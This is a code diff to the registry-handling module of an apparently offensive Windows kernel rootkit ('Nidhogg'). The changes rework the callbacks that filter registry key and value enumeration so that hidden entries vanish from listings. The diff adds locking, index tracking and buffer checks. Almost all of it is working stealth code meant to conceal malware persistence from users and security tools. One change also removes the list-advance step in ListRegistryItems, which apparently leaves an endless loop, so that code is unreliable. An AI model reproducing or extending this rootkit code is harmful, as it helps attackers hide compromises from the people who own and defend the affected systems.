@@ -1,9 +1,18 @@
 #include "pch.h"
 #include "RegistryHandler.h"
 
+static KMUTEX RegistryEnumerationMutex;
+static PVOID volatile RegistryEnumerationOwner = nullptr;
+
+/*
+* Description: Initialize registry lists and the internal enumeration guard.
+* Parameters: There are no parameters.
+* Returns: There is no return value; allocation failures raise an NTSTATUS exception.
+*/
 _IRQL_requires_max_(APC_LEVEL)
 RegistryHandler::RegistryHandler() {
 	this->regCookie = { 0 };
+	KeInitializeMutex(&RegistryEnumerationMutex, 0);
 
 	if (!InitializeList(&this->keysList.Protected))
 		ExRaiseStatus(STATUS_INSUFFICIENT_RESOURCES);
@@ -78,10 +87,34 @@ NTSTATUS OnRegistryNotify(_In_ PVOID context, _In_opt_ PVOID arg1, _In_opt_ PVOI
 		status = NidhoggRegistryHandler->RegNtPreSetValueKeyHandler(static_cast<REG_SET_VALUE_KEY_INFORMATION*>(arg2));
 		break;
 	case RegNtPostEnumerateKey:
-		status = NidhoggRegistryHandler->RegNtPostEnumerateKeyHandler(static_cast<REG_POST_OPERATION_INFORMATION*>(arg2));
+		if (InterlockedCompareExchangePointer(&RegistryEnumerationOwner, nullptr, nullptr) == PsGetCurrentThread())
+			break;
+		status = KeWaitForSingleObject(&RegistryEnumerationMutex, Executive, KernelMode, FALSE, nullptr);
+		if (!NT_SUCCESS(status)) break;
+		InterlockedExchangePointer(&RegistryEnumerationOwner, PsGetCurrentThread());
+		__try {
+			status = NidhoggRegistryHandler->RegNtPostEnumerateKeyHandler(static_cast<REG_POST_OPERATION_INFORMATION*>(arg2));
+		}
+		__except (EXCEPTION_EXECUTE_HANDLER) {
+			status = GetExceptionCode();
+		}
+		InterlockedExchangePointer(&RegistryEnumerationOwner, nullptr);
+		KeReleaseMutex(&RegistryEnumerationMutex, FALSE);
 		break;
 	case RegNtPostEnumerateValueKey:
-		status = NidhoggRegistryHandler->RegNtPostEnumerateValueKeyHandler(static_cast<REG_POST_OPERATION_INFORMATION*>(arg2));
+		if (InterlockedCompareExchangePointer(&RegistryEnumerationOwner, nullptr, nullptr) == PsGetCurrentThread())
+			break;
+		status = KeWaitForSingleObject(&RegistryEnumerationMutex, Executive, KernelMode, FALSE, nullptr);
+		if (!NT_SUCCESS(status)) break;
+		InterlockedExchangePointer(&RegistryEnumerationOwner, PsGetCurrentThread());
+		__try {
+			status = NidhoggRegistryHandler->RegNtPostEnumerateValueKeyHandler(static_cast<REG_POST_OPERATION_INFORMATION*>(arg2));
+		}
+		__except (EXCEPTION_EXECUTE_HANDLER) {
+			status = GetExceptionCode();
+		}
+		InterlockedExchangePointer(&RegistryEnumerationOwner, nullptr);
+		KeReleaseMutex(&RegistryEnumerationMutex, FALSE);
 		break;
 	}
 
@@ -354,7 +387,8 @@ NTSTATUS RegistryHandler::RegNtPostEnumerateKeyHandler(_Inout_ REG_POST_OPERATIO
 	IoctlRegItem item{};
 	IoctlRegItem regPathItem{};
 	UNICODE_STRING keyName;
-	ULONG counter = 0;
+	ULONG rawIndex = 0;
+	ULONG visibleIndex = 0;
 
 	if (!info)
 		return STATUS_SUCCESS;
@@ -388,7 +422,6 @@ NTSTATUS RegistryHandler::RegNtPostEnumerateKeyHandler(_Inout_ REG_POST_OPERATIO
 		CmCallbackReleaseKeyObjectIDEx(regPath);
 		return STATUS_SUCCESS;
 	}
-	keyName.Buffer[keyName.MaximumLength / sizeof(WCHAR)] = L'\0';
 
 	// Rebuilding the KeyInformation without the hidden keys.
 	NTSTATUS status = ObOpenObjectByPointerWithTag(info->Object, OBJ_KERNEL_HANDLE, NULL, KEY_ALL_ACCESS, *CmKeyObjectType, 
@@ -412,49 +445,51 @@ NTSTATUS RegistryHandler::RegNtPostEnumerateKeyHandler(_Inout_ REG_POST_OPERATIO
 		}
 
 		// To address the situtation of finding several protected keys, need to do a while until found an unprotected key.
-		status = ZwEnumerateKey(key, preInfo->Index + counter, preInfo->KeyInformationClass, tempKeyInfo.Get(),
+		status = ZwEnumerateKey(key, rawIndex, preInfo->KeyInformationClass, tempKeyInfo.Get(),
 			preInfo->Length, &resultLength);
 
-		while (status != STATUS_NO_MORE_ENTRIES) {
-			if (!GetNameFromKeyEnumPreInfo(preInfo->KeyInformationClass, tempKeyInfo.Get(), &keyName)) {
-				counter++;
-				status = ZwEnumerateKey(key, preInfo->Index + counter, preInfo->KeyInformationClass, tempKeyInfo.Get(),
-					preInfo->Length, &resultLength);
-				continue;
+		while (NT_SUCCESS(status)) {
+			if (resultLength > preInfo->Length) { status = STATUS_BUFFER_TOO_SMALL; break; }
+			item.KeyPath[0] = L'\0';
+			if (wcsncpy_s(item.KeyPath, REG_KEY_LEN, regPath->Buffer, copyLength) != 0) {
+				status = STATUS_INVALID_BUFFER_SIZE;
+				break;
 			}
-			keyName.Buffer[keyName.MaximumLength / sizeof(WCHAR)] = L'\0';
+			if (!GetNameFromKeyEnumPreInfo(preInfo->KeyInformationClass, tempKeyInfo.Get(), &keyName)) {
+				status = STATUS_INVALID_PARAMETER;
+				break;
+			}
+			WCHAR name[REG_KEY_LEN]{};
+			SIZE_T nameChars = keyName.Length / sizeof(WCHAR);
+			if (nameChars >= REG_KEY_LEN ||
+				!NT_SUCCESS(CopyKernelBuffer(name, sizeof(name), keyName.Buffer, keyName.Length))) {
+				status = STATUS_INVALID_BUFFER_SIZE;
+				break;
+			}
 
 			// Concatenating the key path and name to check against FindRegItem.
 			if (wcscat_s(item.KeyPath, L"\\") != 0) {
-				counter++;
-				status = ZwEnumerateKey(key, preInfo->Index + counter, preInfo->KeyInformationClass, tempKeyInfo.Get(),
-					preInfo->Length, &resultLength);
-				continue;
+				status = STATUS_INVALID_BUFFER_SIZE;
+				break;
 			}
-			if (wcscat_s(item.KeyPath, keyName.Buffer) != 0) {
-				counter++;
-				status = ZwEnumerateKey(key, preInfo->Index + counter, preInfo->KeyInformationClass, tempKeyInfo.Get(),
-					preInfo->Length, &resultLength);
-				continue;
+			if (wcscat_s(item.KeyPath, name) != 0) {
+				status = STATUS_INVALID_BUFFER_SIZE;
+				break;
 			}
 
 			if (!FindRegItem(item)) {
-				*preInfo->ResultLength = resultLength;
-
-				__try {
-					RtlCopyMemory(preInfo->KeyInformation, tempKeyInfo.Get(), resultLength);
+				if (visibleIndex == preInfo->Index) {
+					status = WriteProcessMemory(tempKeyInfo.Get(), PsGetCurrentProcess(),
+						preInfo->KeyInformation, resultLength, KernelMode, false, false);
+					if (NT_SUCCESS(status))
+						status = WriteProcessMemory(&resultLength, PsGetCurrentProcess(),
+							preInfo->ResultLength, sizeof(resultLength), KernelMode, false, false);
+					break;
 				}
-				__except (EXCEPTION_EXECUTE_HANDLER) {
-					NidhoggLogger.Error(DRIVER_PREFIX "Failed to copy the next key item, 0x%x\n", GetExceptionCode());
-				}
+				++visibleIndex;
 			}
-			counter++;
-
-			// To avoid concatenating bad item.
-			item.KeyPath[0] = L'\0';
-
-			wcsncpy_s(item.KeyPath, REG_KEY_LEN, regPath->Buffer, copyLength);
-			status = ZwEnumerateKey(key, preInfo->Index + counter, preInfo->KeyInformationClass, tempKeyInfo.Get(), preInfo->Length, &resultLength);
+			++rawIndex;
+			status = ZwEnumerateKey(key, rawIndex, preInfo->KeyInformationClass, tempKeyInfo.Get(), preInfo->Length, &resultLength);
 		}
 	}
 
@@ -485,7 +520,8 @@ NTSTATUS RegistryHandler::RegNtPostEnumerateValueKeyHandler(_Inout_ REG_POST_OPE
 	IoctlRegItem item{};
 	IoctlRegItem regPathitem{};
 	NTSTATUS status = STATUS_SUCCESS;
-	ULONG counter = 0;
+	ULONG rawIndex = 0;
+	ULONG visibleIndex = 0;
 
 	if (!info)
 		return STATUS_SUCCESS;
@@ -524,7 +560,6 @@ NTSTATUS RegistryHandler::RegNtPostEnumerateValueKeyHandler(_Inout_ REG_POST_OPE
 		CmCallbackReleaseKeyObjectIDEx(regPath);
 		return STATUS_SUCCESS;
 	}
-	valueName.Buffer[valueName.Length / sizeof(WCHAR)] = L'\0';
 
 	// Rebuilding the KeyInformation without the hidden keys.
 	status = ObOpenObjectByPointerWithTag(info->Object, OBJ_KERNEL_HANDLE, NULL, KEY_ALL_ACCESS, *CmKeyObjectType, KernelMode, DRIVER_TAG, &key);
@@ -538,37 +573,40 @@ NTSTATUS RegistryHandler::RegNtPostEnumerateValueKeyHandler(_Inout_ REG_POST_OPE
 	if (tempValueInfo.IsValid()) {
 		item.Type = RegItemType::HiddenValue;
 		wcsncpy_s(item.KeyPath, REG_KEY_LEN, regPath->Buffer, copyLength);
-		status = ZwEnumerateValueKey(key, preInfo->Index + counter, preInfo->KeyValueInformationClass, tempValueInfo.Get(),
+		status = ZwEnumerateValueKey(key, rawIndex, preInfo->KeyValueInformationClass, tempValueInfo.Get(),
 			preInfo->Length, &resultLength);
 
 		// To address the situtation of finding several protected keys, need to do a while until found an unprotected key.
-		while (status != STATUS_NO_MORE_ENTRIES) {
-			if (!GetNameFromValueEnumPreInfo(preInfo->KeyValueInformationClass, preInfo->KeyValueInformation, &valueName)) {
-				counter++;
-				status = ZwEnumerateValueKey(key, preInfo->Index + counter, preInfo->KeyValueInformationClass, tempValueInfo.Get(),
-					preInfo->Length, &resultLength);
-				continue;
+		while (NT_SUCCESS(status)) {
+			if (resultLength > preInfo->Length) { status = STATUS_BUFFER_TOO_SMALL; break; }
+			if (!GetNameFromValueEnumPreInfo(preInfo->KeyValueInformationClass, tempValueInfo.Get(), &valueName)) {
+				status = STATUS_INVALID_PARAMETER;
+				break;
 			}
-			valueName.Buffer[valueName.Length / sizeof(WCHAR)] = L'\0';
 			item.ValueName[0] = L'\0';
 			
-			// Safely copy value name with length validation
-			size_t valueLength = min(valueName.Length / sizeof(WCHAR), REG_VALUE_LEN - 1);
-			wcsncpy_s(item.ValueName, REG_VALUE_LEN, valueName.Buffer, valueLength);
+			size_t valueLength = valueName.Length / sizeof(WCHAR);
+			if (valueLength >= REG_VALUE_LEN ||
+				!NT_SUCCESS(CopyKernelBuffer(item.ValueName, sizeof(item.ValueName) - sizeof(WCHAR),
+					valueName.Buffer, valueName.Length))) {
+				status = STATUS_INVALID_BUFFER_SIZE;
+				break;
+			}
+			item.ValueName[valueLength] = L'\0';
 
 			if (!FindRegItem(item)) {
-				*preInfo->ResultLength = resultLength;
-
-				// Adding the try & except to be sure, copying memory shouldn't cause a problem.
-				__try {
-					RtlCopyMemory(preInfo->KeyValueInformation, tempValueInfo.Get(), resultLength);
+				if (visibleIndex == preInfo->Index) {
+					status = WriteProcessMemory(tempValueInfo.Get(), PsGetCurrentProcess(),
+						preInfo->KeyValueInformation, resultLength, KernelMode, false, false);
+					if (NT_SUCCESS(status))
+						status = WriteProcessMemory(&resultLength, PsGetCurrentProcess(),
+							preInfo->ResultLength, sizeof(resultLength), KernelMode, false, false);
+					break;
 				}
-				__except (EXCEPTION_EXECUTE_HANDLER) {
-					NidhoggLogger.Error(DRIVER_PREFIX "Failed to copy the next value item, 0x%x\n", GetExceptionCode());
-				}
+				++visibleIndex;
 			}
-			counter++;
-			status = ZwEnumerateValueKey(key, preInfo->Index + counter, preInfo->KeyValueInformationClass, tempValueInfo.Get(),
+			++rawIndex;
+			status = ZwEnumerateValueKey(key, rawIndex, preInfo->KeyValueInformationClass, tempValueInfo.Get(),
 				preInfo->Length, &resultLength);
 		}
 	}
@@ -906,10 +944,8 @@ _IRQL_requires_max_(APC_LEVEL)
 bool RegistryHandler::ListRegistryItems(_Inout_ IoctlRegistryList* list, _In_ KPROCESSOR_MODE outputMode) {
 	PLIST_ENTRY currentEntry = nullptr;
 	SIZE_T count = 0;
-	errno_t err = 0;
 	RegItem* item = nullptr;
 	RegistryEntryList* registryList = nullptr;
-	MemoryGuard regGuard = MemoryGuard();
 
 	if (!list)
 		return false;
@@ -952,28 +988,20 @@ bool RegistryHandler::ListRegistryItems(_Inout_ IoctlRegistryList* list, _In_ KP
 		item = CONTAINING_RECORD(currentEntry, RegItem, Entry);
 
 		if (item) {
-			list->Items[count].Type = item->Type;
-
-			if (!regGuard.GuardMemory(list->Items[count].KeyPath, REG_KEY_LEN * sizeof(WCHAR), outputMode))
-				return false;
-			err = wcscpy_s(list->Items[count].KeyPath, REG_KEY_LEN, item->KeyPath);
-			regGuard.UnguardMemory();
-
-			if (err != 0)
+			IoctlRegItem output{};
+			output.Type = item->Type;
+			if (wcscpy_s(output.KeyPath, REG_KEY_LEN, item->KeyPath) != 0)
 				return false;
 
 			if (list->Type == RegItemType::ProtectedValue || list->Type == RegItemType::HiddenValue) {
-				if (!regGuard.GuardMemory(list->Items[count].ValueName, REG_VALUE_LEN * sizeof(WCHAR), outputMode))
-					return false;
-				err = wcscpy_s(list->Items[count].ValueName, REG_VALUE_LEN, item->ValueName);
-				regGuard.UnguardMemory();
-
-				if (err != 0)
+				if (wcscpy_s(output.ValueName, REG_VALUE_LEN, item->ValueName) != 0)
 					return false;
 			}
+			if (!NT_SUCCESS(WriteProcessMemory(&output, PsGetCurrentProcess(),
+				&list->Items[count], sizeof(output), KernelMode, false, false)))
+				return false;
 		}
 		count++;
-		currentEntry = currentEntry->Flink;
 	}
 
 	return true;
